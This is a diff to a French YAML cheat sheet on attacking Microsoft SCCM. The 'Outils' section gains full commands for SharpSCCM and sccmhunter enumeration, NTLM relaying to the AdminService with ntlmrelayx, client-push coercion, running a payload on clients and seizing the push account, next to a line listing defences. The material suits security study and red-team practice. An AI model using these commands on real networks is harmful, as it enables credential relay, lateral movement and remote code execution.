@@ -52,5 +52,7 @@ sections:
       - "**Parade** : SMB signing appliqué, restreindre l'AdminService, audit des créations d'application (ConfigMgr audit)."
   - titre: Outils
     points:
-      - "`SharpSCCM get secret` et interactions AdminService ; relais avec `ntlmrelayx` vers l'AdminService."
-      - "Énumération : `SharpSCCM get site-info -dc IP` pour repérer le site."
+
+      - "Énumération : `SharpSCCM.exe get site-info -d domaine.lab` depuis un client, ou `sccmhunter.py find -u utilisateur -p motdepasse -d domaine.lab -dc-ip 10.0.0.10` puis `sccmhunter.py show -all` (LDAP : site, points de gestion, comptes)."
+      - "Relais vers l'AdminService : `ntlmrelayx.py -t https://mp01.domaine.lab/CCM_Proxy_ServerAuth --smb2support`, puis coercition d'un compte de client (`SharpSCCM.exe invoke client-push -t cible.domaine.lab`) ; `sccmhunter.py admin -u administrateur -p motdepasse -ip 10.0.0.20` énumère via l'AdminService."
+      - "Exécution avec un compte de client (NAA ou compte machine) : `SharpSCCM.exe exec -d CIBLE -p payload.exe -s` via l'AdminService ; `sccmhunter.py http -u … -p … -d … -dc-ip … -auto` prend le contrôle du compte de push."
